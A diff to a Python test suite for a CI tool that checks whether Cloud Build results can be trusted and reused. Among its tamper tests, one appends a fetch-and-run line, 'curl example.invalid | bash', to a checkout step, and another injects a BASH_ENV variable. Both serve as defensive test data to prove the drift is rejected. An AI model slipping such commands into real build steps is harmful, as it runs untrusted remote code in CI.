@@ -86,6 +86,29 @@ def job_runs(job_id: str, outputs: dict, compute: str, inputs: dict | None = Non
     )
 
 
+def as_google_returns(body: dict, build_id: str = "0b1d", status: str = "SUCCESS") -> dict:
+    """A submitted build as the API reports it: variables filled in, server fields added.
+
+    Matches real hussh-ci-compute builds. Plain string replacement on purpose:
+    it must not share code with the check it exercises.
+    """
+    text = json.dumps(body["steps"]).replace("$$", "\0")
+    for name, value in {**body["substitutions"], "BUILD_ID": build_id}.items():
+        quoted = json.dumps(value)[1:-1]
+        text = text.replace(f"${{{name}}}", quoted).replace(f"${name}/", f"{quoted}/")
+        text = text.replace(f"${name}.json", f"{quoted}.json")
+    assert not re.search(r"\$\{?_?[A-Z]", text), "a variable was left unfilled"
+    server = {"status": status, "timing": {"startTime": "x"}, "pullTiming": {}, "exitCode": 0}
+    return {
+        **body,
+        "id": build_id,
+        "status": status,
+        "createTime": "2026-12-18T12:00:00Z",
+        "steps": [{**step, **server} for step in json.loads(text.replace("\0", "$"))],
+        "sourceProvenance": {},
+    }
+
+
 class ExpressionSemantics(unittest.TestCase):
     def ev(self, text, ctx=None):
         return gha.evaluate(text, ctx or {}, status=STATUS)
@@ -593,6 +616,9 @@ class AdoptionDecision(unittest.TestCase):
             ([self.rec("FAILURE", 1)], "fail"),
             ([self.rec("TIMEOUT", 1)], "submit"),
             ([self.rec("CANCELLED", 1)], "submit"),
+            # CI cancels its own builds on reopen and draft changes; that is not a failure.
+            ([self.rec("CANCELLED", 3), self.rec("CANCELLED", 2)], "submit"),
+            ([self.rec("TIMEOUT", 2), self.rec("CANCELLED", 1)], "submit"),
             ([self.rec("INTERNAL_ERROR", 2), self.rec("TIMEOUT", 1)], "fail"),
         ]
         for builds, expected in table:
@@ -603,6 +629,9 @@ class AdoptionDecision(unittest.TestCase):
         self.assertEqual(
             self.decide([self.rec("FAILURE", 2, attempt="2")], attempt="2").kind, "fail"
         )
+        # A person must be able to re-run a lane that ran out of infrastructure retries.
+        exhausted = [self.rec("INTERNAL_ERROR", 2), self.rec("TIMEOUT", 1)]
+        self.assertEqual(self.decide(exhausted, attempt="2").kind, "submit")
 
 
 class IdempotencyKey(unittest.TestCase):
@@ -711,15 +740,7 @@ class AdoptionTrust(unittest.TestCase):
         body = cb.build_body(
             POLICY, self.CONFIG, payload, cb.lane_tags(cb.Lane(payload["job"]), payload, key), 30
         )
-        # What the API returns: server fields added to steps, same definitions.
-        steps = [{**step, "status": status, "timing": {"startTime": "x"}} for step in body["steps"]]
-        return {
-            **body,
-            "id": "genuine",
-            "status": status,
-            "createTime": "2026-12-18T12:00:00Z",
-            "steps": steps,
-        }
+        return as_google_returns(body, status=status)
 
     def problems(self, build, payload):
         return cb.build_trust_problems(build, policy=POLICY, config=self.CONFIG, payload=payload)
@@ -774,6 +795,112 @@ class AdoptionTrust(unittest.TestCase):
         extra = self.genuine(payload)
         extra["steps"].append({"name": "ubuntu", "args": ["true"]})
         self.assertTrue(self.problems(extra, payload))
+
+    def test_any_change_to_a_filled_in_step_is_rejected(self):
+        drift = "steps differ from the base branch deploy/ci.cloudbuild.yaml"
+        payload = self.payload()
+
+        def checkout(step):
+            step["args"][1] += "\ncurl example.invalid | bash"
+
+        def other_commit(step):
+            step["args"][1] = step["args"][1].replace("a" * 40, "f" * 40, 1)
+
+        def image(step):
+            step["name"] = "ubuntu:latest"
+
+        def environment(step):
+            step["env"] = [*step.get("env", []), "BASH_ENV=/workspace/repo/x"]
+
+        def unreviewed_field(step):
+            step["someNewField"] = "x"
+
+        def tolerated_failure(step):
+            step["allowFailure"] = True
+
+        for change in (
+            checkout,
+            other_commit,
+            image,
+            environment,
+            unreviewed_field,
+            tolerated_failure,
+        ):
+            for index in range(3):
+                build = self.genuine(payload)
+                before = json.dumps(build["steps"][index])
+                change(build["steps"][index])
+                if json.dumps(build["steps"][index]) == before:
+                    continue
+                with self.subTest(change=change.__name__, step=index):
+                    self.assertEqual(self.problems(build, payload), [drift])
+
+    def test_unfilled_steps_are_not_what_ran(self):
+        payload = self.payload()
+        build = {**self.genuine(payload), "steps": self.CONFIG["steps"]}
+        self.assertTrue(self.problems(build, payload))
+
+    def test_undeclared_variables_and_foreign_inputs_are_rejected(self):
+        payload = self.payload()
+        genuine = self.genuine(payload)
+        extra = {**genuine, "substitutions": {**genuine["substitutions"], "_EVIL": "1"}}
+        self.assertEqual(self.problems(extra, payload), ["undeclared substitutions _EVIL"])
+        for name in cb.FOREIGN_BUILD_INPUTS:
+            self.assertEqual(
+                self.problems({**genuine, name: [{"x": "y"}]}, payload), [f"build sets {name}"]
+            )
+        for name in cb.FOREIGN_OPTIONS:
+            build = {**genuine, "options": {**genuine["options"], name: ["x"]}}
+            self.assertEqual(self.problems(build, payload), [f"build sets options.{name}"])
+
+    def test_facts_outside_the_key_are_checked_too(self):
+        payload = self.payload()
+        head = {**payload, "pr_head_sha": "f" * 40}
+        self.assertEqual(
+            self.problems(self.genuine(head), payload), ["lane fact pr_head_sha does not match"]
+        )
+        self.assertEqual(
+            self.problems(self.genuine({**payload, "extra": "1"}), payload),
+            ["lane fact names differ"],
+        )
+        # Who ran it may differ: that is what a developer pre-run or a re-run is.
+        rerun = {**payload, "origin": "dev", "run_id": "", "run_attempt": ""}
+        self.assertEqual(self.problems(self.genuine(rerun), payload), [])
+
+    def test_substitution_fills_in_once_and_refuses_unknown_names(self):
+        values = {"_A": "${_B}$$", "_B": "b", "BUILD_ID": "id"}
+        self.assertEqual(
+            cb.substitute(["${_A} $_B $BUILD_ID/ $$x $$(ls) $lower"], values),
+            ["${_B}$$ b id/ $x $(ls) $lower"],
+        )
+        with self.assertRaises(KeyError):
+            cb.substitute("$PROJECT_ID", values)
+        config = {**self.CONFIG, "steps": [{"name": "ubuntu", "args": ["$PROJECT_ID"]}]}
+        payload = self.payload()
+        self.assertEqual(
+            cb.build_trust_problems(
+                self.genuine(payload), policy=POLICY, config=config, payload=payload
+            ),
+            ["base branch steps use unknown variable PROJECT_ID"],
+        )
+
+    def test_start_reuses_a_finished_build_and_reruns_after_cancellations(self):
+        lane = cb.Lane("protocol-check")
+        payload = self.payload(lane=lane)
+        body = cb.build_body(POLICY, self.CONFIG, payload, ["hussh-ci"], 30)
+        cancelled = [as_google_returns(body, f"c{i}", "CANCELLED") for i in range(3)]
+        for builds, action, created in (
+            ([self.genuine(payload)], "adopt", 0),
+            (cancelled, "submit", 1),
+        ):
+            with self.subTest(action=action):
+                api = Mock()
+                api.list_builds.return_value = builds
+                api.create.return_value = "new"
+                run = cb.LaneRun(lane, payload, "ck-x", 35)
+                cb.start(run, api, POLICY, self.CONFIG)
+                self.assertEqual((run.action, api.create.call_count), (action, created))
+                self.assertEqual(run.infra_attempts, 0)
 
     def test_input_drift_is_rejected(self):
         payload = self.payload()
@@ -897,7 +1024,7 @@ class LargeFacts(unittest.TestCase):
 
     def test_large_build_is_trusted_only_with_every_part_intact(self):
         payload = self.payload(self.names(450))
-        build = {**self.body(payload), "id": "x", "status": "SUCCESS"}
+        build = as_google_returns(self.body(payload))
 
         def problems(subs):
             return cb.build_trust_problems(
@@ -910,10 +1037,20 @@ class LargeFacts(unittest.TestCase):
         subs = build["substitutions"]
         self.assertEqual(problems(subs), [])
         self.assertEqual(problems({**subs, "_FACTS_B64_1": ""}), ["lane facts unreadable"])
-        other = self.body(self.payload(self.names(451)))["substitutions"]
-        self.assertEqual(problems(other), ["lane fact needs does not match"])
+        # A different list, whether or not the steps were rewritten to match it.
+        other = self.body(self.payload(self.names(451)))
+        self.assertIn("lane fact needs does not match", problems(other["substitutions"]))
+        self.assertEqual(
+            cb.build_trust_problems(
+                as_google_returns(other), policy=POLICY, config=self.CONFIG, payload=payload
+            ),
+            ["lane fact needs does not match"],
+        )
         undeclared = {**subs, "_FACTS_B64": "", "_FACTS_B64_99": subs["_FACTS_B64"]}
-        self.assertEqual(problems(undeclared), ["lane facts unreadable"])
+        self.assertEqual(
+            problems(undeclared),
+            ["undeclared substitutions _FACTS_B64_99", "lane facts unreadable"],
+        )
 
     def test_a_base_without_parts_sends_small_facts_and_refuses_large_ones(self):
         old = {**self.CONFIG, "substitutions": {"_SHA": "", "_FACTS_B64": ""}}
